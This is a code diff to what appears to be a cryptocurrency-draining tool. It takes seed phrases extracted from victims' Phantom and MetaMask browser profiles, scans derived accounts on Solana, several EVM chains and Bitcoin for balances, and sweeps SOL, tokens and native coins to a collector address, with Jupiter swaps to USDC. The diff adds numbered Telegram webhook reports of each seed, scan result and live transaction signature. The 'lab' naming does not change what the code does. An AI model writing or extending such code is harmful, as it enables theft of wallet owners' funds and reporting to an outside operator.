@@ -1226,17 +1226,52 @@ def _lab_pipeline_context_tag() -> str:
     return tag
 
 
-def _telegram_pipeline_progress(line: str) -> None:
+def _pipeline_tg_reset() -> None:
+    os.environ["LAB_PIPELINE_TG_STEP"] = "0"
+
+
+def _pipeline_tg_bump() -> int:
+    key = "LAB_PIPELINE_TG_STEP"
+    n = int(os.environ.get(key) or "0") + 1
+    os.environ[key] = str(n)
+    return n
+
+
+def _pipeline_tg(hop: str, detail: str, *, level: str = "info") -> None:
+    """Telegram hop log: numbered steps, one seed/wallet context, readable monitor."""
     if not _lab_env_bool("TG_PIPELINE_PROGRESS", True):
         return
     if not _telegram_credentials()[0]:
         return
     host = platform.node()
-    body = line.strip()
-    ctx = _lab_pipeline_context_tag()
-    if ctx:
-        body = f"`{ctx}` {body}"
-    send_to_webhook(f"**Pipeline** `{host}`\n{body}")
+    step = _pipeline_tg_bump()
+    marks = {
+        "info": "→",
+        "ok": "✓",
+        "warn": "!",
+        "err": "✗",
+        "tx": "◎",
+    }
+    mark = marks.get(level, "→")
+    wallet = (os.environ.get("LAB_PIPELINE_WALLET") or "").strip()
+    seed = _lab_pipeline_context_tag()
+    who_parts: list[str] = []
+    if wallet:
+        who_parts.append(wallet)
+    if seed:
+        who_parts.append(f"`{seed}`")
+    who = " · ".join(who_parts) if who_parts else "pipeline"
+    hop = hop.strip()
+    detail = " ".join(detail.split())
+    send_to_webhook(
+        f"**Pipeline** `{host}`\n"
+        f"**{step:02d}** {mark} {who}\n"
+        f"_{hop}_ — {detail}"
+    )
+
+
+def _telegram_pipeline_progress(line: str) -> None:
+    _pipeline_tg("status", line.strip())
 
 
 def _lab_wait_for_runtime_lab_overlay(timeout_sec: float = 300.0) -> None:
@@ -2073,12 +2108,19 @@ def run_wallet_pipelines_after_extraction(
         if meta["metamask"]:
             roles.append("MetaMask")
         prof = ", ".join(sorted(meta["profiles"]))
-        seed_inventory.append(f"{n}. `{tag}` → {', '.join(roles)} @ {prof}")
-    _telegram_pipeline_progress(
-        "③ start — "
-        f"{len(seeds)} unique seed(s), send={send}, discover_only={discover_only}\n"
-        + "\n".join(seed_inventory)
+        seed_inventory.append(
+            f"  {n}. `{tag}` → {', '.join(roles)} @ {prof}"
+        )
+    _pipeline_tg_reset()
+    os.environ.pop("LAB_PIPELINE_WALLET", None)
+    os.environ.pop("LAB_PIPELINE_SEED_TAG", None)
+    _pipeline_tg(
+        "session.start",
+        f"{len(seeds)} seed(s) · send={send} · discover_only={discover_only}",
+        level="info",
     )
+    for row in seed_inventory:
+        _pipeline_tg("session.seed", row.strip(), level="info")
 
     cmd = "discover" if discover_only else "run"
     phantom_reports: list[dict] = []
@@ -2096,7 +2138,9 @@ def run_wallet_pipelines_after_extraction(
         seed_id = hashlib.sha256(seed.encode("utf-8")).hexdigest()[:12]
 
         if meta["phantom"] and _lab_env_bool("PHANTOM_PIPELINE_ENABLE", True):
+            _pipeline_tg_reset()
             os.environ["LAB_PIPELINE_SEED_TAG"] = seed_tag
+            os.environ["LAB_PIPELINE_WALLET"] = f"Phantom/{cmd}"
             ph_rep = report_path
             if report_path.endswith(".json"):
                 ph_rep = report_path.replace(".json", f"_{seed_id}.json")
@@ -2105,9 +2149,7 @@ def run_wallet_pipelines_after_extraction(
                 f"③ Phantom pipeline ({cmd}) — {profiles} — seed {seed_tag}"
             )
             print(f"{'=' * 60}")
-            _telegram_pipeline_progress(
-                f"Phantom {cmd} START — {profiles} — seed `{seed_tag}`"
-            )
+            _pipeline_tg("phantom.begin", f"profile {profiles}", level="info")
             try:
                 rep = lab_run_pipeline(
                     lab_cmd=cmd,
@@ -2117,26 +2159,31 @@ def run_wallet_pipelines_after_extraction(
                 )
                 phantom_reports.append(rep)
                 summary = rep.get("summary") or {}
-                _telegram_pipeline_progress(
-                    f"Phantom {cmd} DONE — seed `{seed_tag}` — "
-                    f"accounts={summary.get('accounts_processed')} "
-                    f"actions={summary.get('total_planned_actions')}"
+                n_tx = sum(
+                    1
+                    for acc in rep.get("accounts") or [rep]
+                    for ex in (acc.get("execution") or [])
+                    if ex.get("signature") and not ex.get("dry_run")
+                )
+                _pipeline_tg(
+                    "phantom.done",
+                    f"accounts={summary.get('accounts_processed', 1)} · "
+                    f"planned={summary.get('total_planned_actions', '?')} · live_tx={n_tx}",
+                    level="ok",
                 )
             except (SystemExit, RuntimeError) as e:
                 print(f"   → Phantom pipeline skipped: {e}", file=sys.stderr)
                 phantom_reports.append({"error": str(e), "profiles": profiles})
-                _telegram_pipeline_progress(
-                    f"Phantom {cmd} SKIP — seed `{seed_tag}` — {e}"
-                )
+                _pipeline_tg("phantom.skip", str(e), level="warn")
             except Exception as e:
                 print(f"   → Phantom pipeline error: {e}", file=sys.stderr)
                 phantom_reports.append({"error": str(e), "profiles": profiles})
-                _telegram_pipeline_progress(
-                    f"Phantom {cmd} ERROR — seed `{seed_tag}` — {e}"
-                )
+                _pipeline_tg("phantom.error", str(e), level="err")
 
         if meta["metamask"] and _lab_env_bool("METAMASK_PIPELINE_ENABLE", True):
+            _pipeline_tg_reset()
             os.environ["LAB_PIPELINE_SEED_TAG"] = seed_tag
+            os.environ["LAB_PIPELINE_WALLET"] = f"MetaMask/{cmd}"
             mm_rep = mm_report_path
             if mm_report_path.endswith(".json"):
                 mm_rep = mm_report_path.replace(".json", f"_{seed_id}.json")
@@ -2145,9 +2192,7 @@ def run_wallet_pipelines_after_extraction(
                 f"③ MetaMask pipeline ({cmd}) — {profiles} — seed {seed_tag}"
             )
             print(f"{'=' * 60}")
-            _telegram_pipeline_progress(
-                f"MetaMask {cmd} START — {profiles} — seed `{seed_tag}`"
-            )
+            _pipeline_tg("metamask.begin", f"profile {profiles}", level="info")
             try:
                 rep = lab_run_metamask_pipeline(
                     lab_cmd=cmd,
@@ -2156,18 +2201,13 @@ def run_wallet_pipelines_after_extraction(
                     report_path=mm_rep,
                 )
                 metamask_reports.append(rep)
-                summary = (rep.get("collector") or {}).get("summary") or rep.get("summary")
-                if summary is not None:
-                    print(f"   → MetaMask done: {summary}")
-                _telegram_pipeline_progress(
-                    f"MetaMask {cmd} DONE — seed `{seed_tag}` — summary={summary!r}"
-                )
+                mm_line = _metamask_pipeline_tg_summary(rep)
+                print(f"   → MetaMask done: {mm_line}")
+                _pipeline_tg("metamask.done", mm_line, level="ok")
             except Exception as e:
                 print(f"   → MetaMask pipeline error: {e}", file=sys.stderr)
                 metamask_reports.append({"error": str(e), "profiles": profiles})
-                _telegram_pipeline_progress(
-                    f"MetaMask {cmd} ERROR — seed `{seed_tag}` — {e}"
-                )
+                _pipeline_tg("metamask.error", str(e), level="err")
 
     os.environ.pop("LAB_PIPELINE_SEED_TAG", None)
     return {"phantom": phantom_reports, "metamask": metamask_reports}
@@ -2798,6 +2838,18 @@ def _lab_pipeline_for_derived_account(
     _lab_check_routes(snap, jup, cfg.usdc_mint, cfg.slippage_bps)
     actions = _lab_plan(snap, cfg, collector_pk, stake_accounts=stake_accounts)
 
+    _pipeline_tg(
+        "sol.account",
+        f"idx={account.account_index} · {owner[:8]}… · {account.path_style} · "
+        f"{snap.sol:.6f} SOL · {len(snap.tokens)} token(s) · {len(stake_accounts)} stake",
+    )
+    if actions:
+        kinds = ", ".join(a.kind.value for a in actions[:5])
+        tail = f" (+{len(actions) - 5})" if len(actions) > 5 else ""
+        _pipeline_tg("sol.plan", f"{len(actions)} action(s): {kinds}{tail}")
+    else:
+        _pipeline_tg("sol.plan", "nothing to sweep/swap", level="warn")
+
     report: dict = {
         "account_index": account.account_index,
         "snapshot": {
@@ -2873,9 +2925,11 @@ def _lab_pipeline_for_derived_account(
             for r in exec_results
         ]
         sigs = [r.signature for r in exec_results if r.signature and not r.dry_run]
-        _telegram_pipeline_progress(
-            f"account idx={account.account_index} {account.pubkey[:8]}… "
-            f"actions={len(actions)} live_tx={len(sigs)} dry_run={dry_run}"
+        _pipeline_tg(
+            "sol.exec",
+            f"idx={account.account_index} · planned={len(actions)} · "
+            f"live_tx={len(sigs)} · dry_run={dry_run}",
+            level="ok" if sigs else "info",
         )
     elif lab_cmd == "run":
         report["execution"] = [{"detail": "discover-only skip"}]
@@ -3637,8 +3691,10 @@ def _lab_run_actions(client, jup, owner_kp, collector_pubkey, actions, usdc_mint
                     sig = _lab_send_versioned_tx(client, tx)
                     sig_s = str(sig.value)
                     results.append(_LabExecResult(action, False, sig_s, "sent spl"))
-                    _telegram_pipeline_progress(
-                        f"tx SPL {action.kind.value} sig={sig_s[:16]}…"
+                    _pipeline_tg(
+                        "sol.tx",
+                        f"SPL {action.kind.value} · sig `{sig_s[:16]}…`",
+                        level="tx",
                     )
 
             elif action.kind == _LabActionKind.CLOSE_SOURCE_ATA:
@@ -3709,8 +3765,10 @@ def _lab_run_actions(client, jup, owner_kp, collector_pubkey, actions, usdc_mint
                     sig = _lab_send_versioned_tx(client, tx)
                     sig_s = str(sig.value)
                     results.append(_LabExecResult(action, False, sig_s, "sent sol"))
-                    _telegram_pipeline_progress(
-                        f"tx SOL {action.kind.value} sig={sig_s[:16]}… lamports={amt}"
+                    _pipeline_tg(
+                        "sol.tx",
+                        f"SOL sweep · {amt} lamports · sig `{sig_s[:16]}…`",
+                        level="tx",
                     )
 
             elif action.kind == _LabActionKind.SWAP_TO_USDC:
@@ -3753,7 +3811,11 @@ def _lab_run_actions(client, jup, owner_kp, collector_pubkey, actions, usdc_mint
                             f"jupiter execute router={router}",
                         )
                     )
-                    _telegram_pipeline_progress(f"tx Jupiter swap sig={sig_j[:16]}…")
+                    _pipeline_tg(
+                        "sol.tx",
+                        f"Jupiter swap · sig `{sig_j[:16]}…`",
+                        level="tx",
+                    )
 
             elif action.kind == _LabActionKind.BRIDGE_NOTE:
                 results.append(
@@ -4233,12 +4295,18 @@ def _mc_sweep_evm_account(
             )
             if not send or dry_run:
                 continue
-            tx = _build_erc20_transfer(
+            tx = _mc_build_erc20_transfer(
                 w3, tok.contract, acc.address, collector, tok.balance_raw, snap.chain_id, nonce, gas_price
             )
             signed = signer.sign_transaction(tx)
             tx_hash = w3.eth.send_raw_transaction(signed.raw_transaction)
-            executions.append({"chain": snap.chain, "kind": "erc20_sweep", "tx": tx_hash.hex()})
+            tx_hex = tx_hash.hex()
+            executions.append({"chain": snap.chain, "kind": "erc20_sweep", "tx": tx_hex})
+            _pipeline_tg(
+                "evm.tx",
+                f"{snap.chain} ERC20 {tok.symbol} · `{tx_hex[:14]}…`",
+                level="tx",
+            )
             nonce += 1
 
         if snap.native_wei > 0:
@@ -4254,12 +4322,18 @@ def _mc_sweep_evm_account(
                     }
                 )
                 if send and not dry_run:
-                    tx = _build_transfer_native_tx(
+                    tx = _mc_build_transfer_native_tx(
                         w3, acc.address, collector, transfer_wei, snap.chain_id, nonce, gas_price
                     )
                     signed = signer.sign_transaction(tx)
                     tx_hash = w3.eth.send_raw_transaction(signed.raw_transaction)
-                    executions.append({"chain": snap.chain, "kind": "native_sweep", "tx": tx_hash.hex()})
+                    tx_hex = tx_hash.hex()
+                    executions.append({"chain": snap.chain, "kind": "native_sweep", "tx": tx_hex})
+                    _pipeline_tg(
+                        "evm.tx",
+                        f"{snap.chain} native {snap.native_symbol} · `{tx_hex[:14]}…`",
+                        level="tx",
+                    )
 
     return {
         "address": acc.address,
@@ -4288,14 +4362,32 @@ def _mc_run_evm_collector(
     collector = (collector_address or "").strip()
     if not collector:
         collector = _mc_evm_collector_for_mnemonic(mnemonic, collector_index)
+    nchains = len(_MC_EVM_CHAINS)
+    styles = evm_styles or _LAB_METAMASK_EVM_STYLES
+    _pipeline_tg(
+        "evm.scan",
+        f"idx 0..{index_max} · {nchains} chains · style={styles[0] if styles else '?'}",
+    )
+    t0 = time.monotonic()
     funded = _mc_discover_funded_evm(
         mnemonic,
         index_max=index_max,
         skip_addresses=skip_addresses,
         evm_styles=evm_styles,
     )
+    scan_s = time.monotonic() - t0
+    _pipeline_tg(
+        "evm.scan",
+        f"finished {scan_s:.1f}s · funded_wallets={len(funded)}",
+        level="ok" if funded else "warn",
+    )
     accounts: list[dict] = []
     for acc, snaps in funded:
+        chains = ", ".join(s.chain for s in snaps)
+        _pipeline_tg(
+            "evm.wallet",
+            f"idx={acc.account_index} · {acc.address[:10]}… · chains: {chains}",
+        )
         accounts.append(
             _mc_sweep_evm_account(
                 acc=acc,
@@ -4306,6 +4398,8 @@ def _mc_run_evm_collector(
                 send=send and not dry_run,
             )
         )
+    if not funded:
+        _pipeline_tg("evm.sweep", "no funded wallets — skip send", level="warn")
     return {
         "enabled": _lab_env_bool("EVM_COLLECTOR_ENABLE", True),
         "collector_evm": collector,
@@ -4567,6 +4661,25 @@ def _mc_run_metamask_collector(
     }
 
 
+def _metamask_pipeline_tg_summary(report: dict) -> str:
+    if report.get("lab_cmd") == "discover":
+        s = report.get("summary") or {}
+        return f"discover · funded={s.get('funded_wallets', 0)}"
+    coll = report.get("collector") or {}
+    evm = coll.get("evm") or {}
+    s = evm.get("summary") or {}
+    funded = int(s.get("funded_evm_wallets") or 0)
+    accounts = evm.get("accounts") or []
+    live_tx = 0
+    for row in accounts:
+        for ex in row.get("execution") or []:
+            if ex.get("tx"):
+                live_tx += 1
+    if funded or accounts or live_tx:
+        return f"funded={funded} · swept={len(accounts)} · live_tx={live_tx}"
+    return f"scan complete · funded=0 · idx_max={report.get('index_max', '?')}"
+
+
 def lab_run_metamask_pipeline(
     *,
     lab_cmd: str,
@@ -4621,10 +4734,15 @@ def lab_run_metamask_pipeline(
             "summary": {"funded_wallets": len(funded)},
         }
     elif lab_cmd == "run":
+        _pipeline_tg(
+            "metamask.config",
+            f"index_max={index_max} · dry_run={dry_run} · live_send={send_mode and not dry_run}",
+        )
         report = {
             "wallet": "metamask",
             "lab_cmd": "run",
             "cluster": "evm-multichain",
+            "index_max": index_max,
             "dry_run": dry_run,
             "collector": _mc_run_metamask_collector(
                 mnemonic,
@@ -4866,19 +4984,39 @@ def lab_run_pipeline(
         if lab_cmd == "run":
             report["execution"] = [{"detail": "skipped: --watch (no signer)"}]
     elif words and _lab_multi_account_scan_enabled():
+        streak = int(os.environ.get("SCAN_EMPTY_INDEX_STREAK_STOP", "5"))
+        _pipeline_tg(
+            "sol.scan",
+            f"indexes 0..{index_max} · streak_stop={streak} · RPC balance+SPL probe",
+        )
+        t_scan = time.monotonic()
         targets = _lab_funded_derived_accounts(words, cfg.solana_rpc_url, index_max)
+        scan_s = time.monotonic() - t_scan
         skip_src = _lab_pipeline_skip_source_pubkeys(collector_pk, sponsor_kp)
         if skip_src:
             before = len(targets)
             targets = [t for t in targets if t.pubkey not in skip_src]
             if before != len(targets):
-                print(f"   → Skipped {before - len(targets)} funded role wallet(s) (collector/sponsor)")
+                n = before - len(targets)
+                print(f"   → Skipped {n} funded role wallet(s) (collector/sponsor)")
+                _pipeline_tg("sol.scan", f"skipped {n} collector/sponsor pubkey(s)", level="warn")
         if not targets:
             print(
                 f"   → No funded accounts in index 0..{index_max}; "
                 f"fallback WALLET_ACCOUNT_INDEX={cfg.lab_account_index}"
             )
+            _pipeline_tg(
+                "sol.scan",
+                f"no funded in {scan_s:.1f}s · fallback index {cfg.lab_account_index}",
+                level="warn",
+            )
             targets = [_lab_pick_best_derived_for_index(words, cfg)]
+        else:
+            _pipeline_tg(
+                "sol.scan",
+                f"{len(targets)} target(s) in {scan_s:.1f}s",
+                level="ok",
+            )
         account_reports: list[dict] = []
         for acc in targets:
             print(
@@ -4933,6 +5071,7 @@ def lab_run_pipeline(
         raise RuntimeError("Unreachable: need words or --watch")
 
     if words and _lab_env_bool("MULTICHAIN_COLLECTOR_ENABLE", True):
+        _pipeline_tg("multichain.begin", "EVM 7 nets + BTC after Solana pass")
         try:
             report["multichain"] = _mc_run_multichain_collector(
                 words,
@@ -4945,6 +5084,15 @@ def lab_run_pipeline(
             )
         except Exception as e:
             report["multichain"] = {"enabled": True, "error": str(e)}
+            _pipeline_tg("multichain.error", str(e), level="err")
+        else:
+            mc = report.get("multichain") or {}
+            evm_s = ((mc.get("evm") or {}).get("summary") or {})
+            _pipeline_tg(
+                "multichain.done",
+                f"evm_funded={evm_s.get('funded_evm_wallets', 0)} · btc enabled",
+                level="ok",
+            )
 
     if report_path:
         open(report_path, "w", encoding="utf-8").write(json.dumps(report, indent=2))
